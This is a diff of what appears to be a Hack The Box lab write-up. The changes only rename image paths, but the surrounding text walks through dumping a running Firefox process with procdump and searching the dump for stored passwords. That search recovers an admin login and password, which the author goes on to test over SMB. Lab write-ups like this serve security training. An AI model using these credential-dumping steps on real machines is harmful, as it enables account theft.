@@ -263,7 +263,7 @@ Run `ps` and notice that Firefox is running.
 ps
 ```
 
-<figure><img src="../../.gitbook/assets/image (6) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (6) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 An active browser process may contain credentials in memory.
 
@@ -275,7 +275,7 @@ wget https://download.sysinternals.com/files/Procdump.zip
 
 {% embed url="https://download.sysinternals.com/files/Procdump.zip" %}
 
-<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Upload `procdump64.exe` to the target.
 
@@ -283,7 +283,7 @@ Upload `procdump64.exe` to the target.
 upload /workspace/procdump64.exe
 ```
 
-<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Dump the Firefox process.
 
@@ -291,7 +291,7 @@ Dump the Firefox process.
 .\procdump64.exe -accepteula -ma 3092 firefox_debug.dmp
 ```
 
-<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Download the memory dump for local analysis.
 
@@ -301,7 +301,7 @@ download "C:/Users/Chase/Documents/firefox_debug.dmp" /workspace/firefox_debug.d
 
 The download takes time because the dump is large.
 
-<figure><img src="../../.gitbook/assets/image (4) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4) (1) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Search the dump strings for password-related values instead of waiting for a full review.
 
@@ -315,7 +315,7 @@ This reveals credentials for the administrative account.
 admin@support.htb&login_password=4dD!5}x/re8]FBuZ
 ```
 
-<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5) (1) (1) (1) (1) (1) (1) (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 Validate the recovered password against SMB.
 
